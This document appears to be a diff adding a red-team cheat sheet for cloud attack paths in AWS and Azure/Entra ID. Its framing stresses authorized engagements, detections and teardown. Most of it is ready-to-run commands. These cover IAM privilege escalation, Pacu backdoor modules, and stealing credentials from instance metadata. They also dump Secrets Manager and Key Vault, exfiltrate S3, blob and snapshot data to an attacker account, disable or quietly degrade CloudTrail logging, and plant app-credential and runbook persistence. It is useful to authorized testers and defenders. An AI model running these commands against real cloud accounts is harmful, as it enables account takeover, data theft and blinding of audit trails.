@@ -1,0 +1,234 @@
+cloud — cloud attack-path field reference (AWS · Azure / Entra ID)
+==================================================================
+The altitude above the per-service cloud commands: how an attacker moves through
+a cloud estate — enumerate, escalate, persist, exfil — and the IAM paths and
+tooling (Pacu for AWS, AzureHound / ROADtools for Azure) that walk it. Companion
+to ~/ad (the on-prem AD-to-cloud seam: ADCS, Kerberos, trusts, Entra PRT abuse),
+~/hacktheplanet (per-service syntax) and ~/ippsec (the method). The structured,
+paired-detection view of these attacks is ~/companion (`htpx`), canonical for the
+«ids» below; the blue mirror — what each call trips in CloudTrail / Azure Activity
+/ Entra sign-in logs — rides along in each htpx pair (PURPLE-TEAM.md stays on-prem
+Windows and deliberately carries no cloud detections).
+
+Folds in vim/neovim (modeline at the bottom wires it): `cloud` to open, `za` toggle
+a fold, `zM` close all, `zR` open all. (`cloud` opens read-only by design — see
+~/hacktheplanet's header; use `cloud -w` for deliberate editing of the reference.)
+
+SCOPE FIRST. A cloud tenant is someone's production, and a single IAM call can
+exfil a database or blind the audit trail for the whole account. Everything here
+is for AUTHORIZED engagements with written ROE and an explicit cloud scope — a
+subscription ID, an AWS account ID, a tenant ID. The scope guard (~/companion's
+`scope`) checks hostnames and IPs; it does NOT understand a cloud account boundary,
+so the account/subscription/tenant you are allowed to touch is on YOU to hold in
+your head and your notes (`note`). `<ACCOUNT_ID>`, `<TENANT_ID>`, `<SUB_ID>`,
+`<ROLE_ARN>`, `<REFRESH_TOKEN>` are fill slots; nothing is substituted into this file.
+
+
+The cloud loop — same shape on every provider
+++++++++++++++++++++++++++++++++++++++++
+# Four beats, and they repeat at every altitude (account, subscription, resource):
+#   1. ENUMERATE   who am I, what can this identity do, what is reachable
+#   2. ESCALATE    turn the permission you have into the one you want (usually IAM)
+#   3. PERSIST     plant an identity/credential that survives a password reset
+#   4. EXFIL/IMPACT read the data, or deny it
+
+# 1. ENUMERATE — always start here; the whole graph falls out of it.
+aws sts get-caller-identity                 # who am I, which account
+az ad signed-in-user show                   # Entra: who am I
+az account show                             # which subscription/tenant
+# then map the graph, don't guess it:
+pacu          # AWS: run iam__enum_permissions, then iam__privesc_scan   «aws-iam-privesc-policy»
+azurehound    # Azure/Entra: full directory + ARM role graph → BloodHound  «azuread-azurehound»
+
+# The enumerate step is READ-ONLY and usually allowed to the identity by default —
+# which is why it is quiet and why detection keys on VOLUME/BREADTH, not any one call.
+# BloodHound/AzureHound then shows you beats 2-3 as graph edges: "this SP can add its
+# own credential", "this role is PassRole-able to admin", "this PIM role is eligible".
+////////////////////////////////////////
+
+
+AWS — IAM privilege-escalation paths + Pacu
+++++++++++++++++++++++++++++++++++++++++
+# You rarely land as admin; you land as a principal with ONE of the ~20 permissions
+# that REACH admin. Pacu's iam__privesc_scan enumerates which of them your creds hold.
+# The three archetypes, loudest to quietest:
+
+# (a) SELF-GRANT — attach an admin policy to yourself in one call.   «aws-iam-privesc-policy»
+aws iam attach-user-policy --user-name <me> \
+  --policy-arn arn:aws:iam::aws:policy/AdministratorAccess
+aws iam create-policy-version --policy-arn <customer-policy> \
+  --policy-document file://admin.json --set-as-default      # quieter: version an existing policy
+
+# (b) PASSROLE — never touch your own identity; pass a privileged role to compute you
+#     control and read ITS creds from metadata. The event is on the LAUNCH call, not a
+#     "PassRole" event — that is why it is the path most often missed on defense.
+aws iam list-roles --query 'Roles[?contains(AssumeRolePolicyDocument, `ec2`)].Arn'
+aws ec2 run-instances --iam-instance-profile Arn=<privileged-profile> --image-id <ami> ...
+aws lambda create-function --role <privileged-role> --runtime python3.12 ...  # read env creds
+
+# (c) ASSUMEROLE — a role whose trust policy is too broad is a free upgrade.
+aws sts assume-role --role-arn <ROLE_ARN> --role-session-name s
+
+# Pacu is the workflow, not just a scanner — it keeps session state and chains modules:
+pacu
+  > import_keys <profile>              # pull creds from ~/.aws into a Pacu session
+  > run iam__enum_permissions          # what can I do
+  > run iam__privesc_scan              # which of the known paths can I walk
+  > run iam__backdoor_users_keys       # persistence: a second access key    «aws-iam-backdoor-key»
+  > run ec2__enum                      # reachable compute for PassRole / SSM
+////////////////////////////////////////
+
+
+AWS — exec, secrets, metadata, and blinding the trail
+++++++++++++++++++++++++++++++++++++++++
+# EXEC without SSH — Systems Manager runs code as root over the control plane, bypassing
+# every security-group ingress rule. Default on Amazon Linux + most golden AMIs.   «aws-ssm-command-exec»
+aws ssm describe-instance-information --query 'InstanceInformationList[].InstanceId'
+aws ssm send-command --document-name AWS-RunShellScript \
+  --targets Key=instanceids,Values=<i-id> --parameters 'commands=["id"]'
+aws ssm start-session --target <i-id>        # interactive root shell, no SSH, no open port
+
+# INSTANCE METADATA — the Capital One path. Any SSRF (or a foothold) on an IMDSv1 box
+# hands you the instance role's temporary creds; use them from your own machine.   «aws-imds-creds»
+curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/            # role name
+curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/<role>      # the creds
+# IMDSv2 (token-required, hop-limit 1) defeats SSRF — the precondition is a v1-answering box.
+
+# SECRETS — the passwords/keys are in the managed stores now, decrypted for you on read. «aws-secrets-manager-dump»
+aws secretsmanager list-secrets --query 'SecretList[].Name'
+for s in $(aws secretsmanager list-secrets --query 'SecretList[].Name' --output text); do
+  aws secretsmanager get-secret-value --secret-id "$s" --query SecretString --output text; done
+aws ssm get-parameters --names <name> --with-decryption --query 'Parameters[].Value'  # SecureString
+
+# EXFIL — S3 at scale, or share a snapshot out to an attacker-owned account.
+aws s3 sync s3://<bucket> ./loot --quiet                                   «aws-s3-mass-exfil»
+aws ec2 modify-snapshot-attribute --snapshot-id <snap> --attribute createVolumePermission \
+  --operation-type add --user-ids <attacker-acct>                          «aws-snapshot-share-exfil»
+
+# BLIND THE TRAIL — do this BEFORE the loud work; mutation beats deletion (looks on, logs less).
+aws cloudtrail stop-logging --name <trail>                                  # loud; GuardDuty fires «aws-cloudtrail-disable»
+aws cloudtrail put-event-selectors --trail-name <trail> \
+  --event-selectors '[{"ReadWriteType":"WriteOnly","IncludeManagementEvents":false}]'   # quiet
+////////////////////////////////////////
+
+
+Azure / Entra ID — tokens, AzureHound, and the directory
+++++++++++++++++++++++++++++++++++++++++
+# Azure auth is a TOKEN world, not a password world. You phish or steal a token, refresh
+# it, and switch audiences (Graph / ARM / Key Vault) with the same refresh token.
+# Get a foothold token: device-code phish is the classic.   «device-code-phish» «aitm-phish» «consent-grant»
+#   (ROADtools / AADInternals do the phishing + token juggling; az/Graph do the acting.)
+
+# ENUMERATE the whole tenant — the cloud twin of SharpHound. Member read access is enough. «azuread-azurehound»
+azurehound -r <REFRESH_TOKEN> list --tenant <TENANT_ID> -o output.json
+azurehound -u <user> -p <pass>  list --tenant <TENANT_ID> -o output.json
+# ingest output.json → BloodHound CE → run the Azure path queries. It surfaces:
+#   - a service principal with RoleManagement.ReadWrite.Directory (→ grant yourself GA)
+#   - an app you own that can add its own credential          «sp-cred-backdoor»
+#   - an eligible PIM role, a dynamic group you can join, an Owner edge on a subscription
+
+# ESCALATE / PERSIST in the directory:
+az rest -m POST -u 'https://graph.microsoft.com/v1.0/servicePrincipals/<id>/addPassword'  # app cred backdoor «sp-cred-backdoor»
+# assign a privileged directory role (GA, Privileged Role Admin, etc.)       «entra-directory-role»
+az rest -m POST -u 'https://graph.microsoft.com/v1.0/directoryRoles/<id>/members/$ref' \
+  -b '{"@odata.id":"https://graph.microsoft.com/v1.0/directoryObjects/<me>"}'
+# illicit OAuth consent — a tenant-wide app grant that survives password resets  «consent-grant»
+
+# ROADtools is the Azure red-team swiss-army: roadrecon dumps the directory offline,
+# roadtx mints/refreshes tokens and drives the device-code + PRT flows.
+roadrecon auth -r <REFRESH_TOKEN> --tenant <TENANT_ID> ; roadrecon dump ; roadrecon gui
+////////////////////////////////////////
+
+
+Azure — the resource plane (ARM)
+++++++++++++++++++++++++++++++++++++++++
+# Once you hold a subscription role (Contributor is everywhere), the resources ARE the
+# attack surface. All of this is ARM control-plane and lands in the Activity Log.
+
+# EXEC on a VM guest — no RDP/SSH needed.                                     «azure-vm-runcommand»
+az vm run-command invoke -g <rg> -n <vm> --command-id RunShellScript --scripts "id"
+
+# MANAGED IDENTITY token theft — from a foothold on an MI-enabled resource, become it. «azure-managed-identity-token»
+curl -s -H "Metadata: true" \
+ "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/"
+# system-assigned identities are routinely Contributor on the RG → code-on-box becomes own-the-RG.
+
+# KEY VAULT — the directory of secrets; a reader role drains it.              «azure-keyvault-secret-dump»
+az keyvault secret list --vault-name <vault> --query '[].id'
+az keyvault secret show --id <secret-id> --query value -o tsv
+
+# STORAGE — list the account key (full data-plane access) or mint a SAS, then pull blobs. «azure-storage-key-exfil»
+az storage account keys list -n <acct> -g <rg> --query '[0].value' -o tsv
+az storage blob download-batch --account-name <acct> --account-key <key> -s <container> -d ./loot
+
+# AUTOMATION — serverless code that runs AS the account's identity; also durable persistence. «azure-automation-runbook»
+az automation runbook create -g <rg> --automation-account-name <acct> -n pwn --type PowerShell
+az automation runbook replace-content -g <rg> --automation-account-name <acct> -n pwn --content @payload.ps1
+az automation runbook publish  -g <rg> --automation-account-name <acct> -n pwn
+az automation runbook start    -g <rg> --automation-account-name <acct> -n pwn   # a webhook/schedule = persistence
+////////////////////////////////////////
+
+
+Credential sources & the toolbox
+++++++++++++++++++++++++++++++++++++++++
+# WHERE CREDS LIVE (hunt these first, per provider):
+#   AWS    ~/.aws/credentials · env AWS_* · EC2 IMDS · Secrets Manager · SSM SecureString ·
+#          ECS task metadata · Terraform state · CI/CD variables
+#   Azure  ~/.azure/ · env · VM/Function managed-identity IMDS · Key Vault · App Service
+#          settings · refresh tokens in token caches (.azure/msal_token_cache) · PRT on a joined host
+#   Entra  stolen access/refresh tokens, device-code sessions, illicit consent grants, app secrets
+
+# THE TOOLBOX — what each thing is for (not all installed by default; --install / mise / pipx):
+#   awscli / az          the first-party CLIs; most of the above is just these two
+#   pacu                 AWS exploitation framework — enum, privesc scan, backdoor, exfil modules
+#   azurehound           SpecterOps BloodHound collector for Entra + Azure RM (the graph)
+#   roadtools (roadrecon/roadtx)  dirkjanm — offline directory dump + token/PRT/device-code juggling
+#   MicroBurst / PowerZure        NetSPI/PowerShell Azure attack toolkits
+#   ScoutSuite / Prowler / cloudsplaining   audit-side recon: find the misconfig before you walk it
+#   trufflehog / gitleaks         find the keys that got you in, in repos/CI logs, in the first place
+
+# These are documented here, not probed by the shell — a tool the cheatsheet merely mentions
+# does not go in install/tools.lst (that list is only what offensive.zsh invokes by bare name).
+////////////////////////////////////////
+
+
+OPSEC — what the blue team sees, and the paired detections
+++++++++++++++++++++++++++++++++++++++++
+# THE CLOUD DETECTION TRUTH: the quiet attacks produce a READ or a LOCAL call, so the signal
+# is almost never the act itself — it is the PATTERN or the USE. Internalise these, because
+# they tell you where you are loud and where you are not:
+#   - ENUMERATION (pacu/azurehound) is allowed reads → caught only on VOLUME + BREADTH burst.
+#   - IMDS / managed-identity theft is LOCAL → no cloud event at the mint; the tell is the
+#     stolen session used from a NEW source IP (GuardDuty InstanceCredentialExfiltration).  «aws-imds-cloudtrail»
+#   - SECRET reads ARE the event but blend into volume → breadth-per-principal is the net.   «aws-secrets-cloudtrail»
+#   - DATA-PLANE reads (S3 object GET, Azure blob GET) are OFF by default — enable data events
+#     and StorageRead or the exfil is invisible even in hindsight.
+#   - PASSROLE has no event of its own — it rides the RunInstances/CreateFunction call.       «aws-iam-privesc-cloudtrail»
+#   - LOG-BLINDING is itself logged (it is the last entry) → a real-time alert catches it,
+#     a nightly search does not. An org trail + SCP denying StopLogging is the durable answer. «aws-cloudtrail-disable-audit»
+
+# EVERY red id above is paired to its detection in the companion — read the attack beside the
+# query it trips:  htpx <id>        (or `htpx` and fuzzy-pick)
+# The honest gaps are written INTO each blue entry (SAS carries no principal; Graph-activity
+# and blob logs are off by default; the actor=target self-grant test is string-shape-fragile).
+
+# STAND-DOWN: cloud artifacts are account-wide and outlive your shell — a backdoored access
+# key, an app credential, a runbook on a schedule, a shared snapshot. Note each one as you
+# plant it (`note`) and REMOVE it at the end of the engagement; .gitignore cannot help you
+# with a credential you left live in someone's tenant.
+////////////////////////////////////////
+
+
+Decision shortcut — I have X, I want Y
+++++++++++++++++++++++++++++++++++++++++
+# A foothold token/creds, want the lay of the land → pacu iam__enum / azurehound → BloodHound
+# A low-priv principal, want admin               → iam__privesc_scan (AWS) / PIM+role edges (Azure)
+# Code execution on a cloud VM, no SSH           → SSM send-command (AWS) / az vm run-command (Azure)
+# Creds on a box, want MORE creds                → IMDS role/MI token → Secrets Manager / Key Vault
+# Want persistence that survives a reset         → backdoor access key / app credential / runbook
+# Want the data                                  → S3 sync / blob download / snapshot share
+# About to be loud                               → check what's logged; blind the trail FIRST if ROE allows
+# Rule of the loop: enumerate before you act, note before you plant, tear down before you leave.
+////////////////////////////////////////
+
+# vim: set fdm=marker fmr=++++++++++++++++++++++++++++++++++++++++,//////////////////////////////////////// fdl=0 :
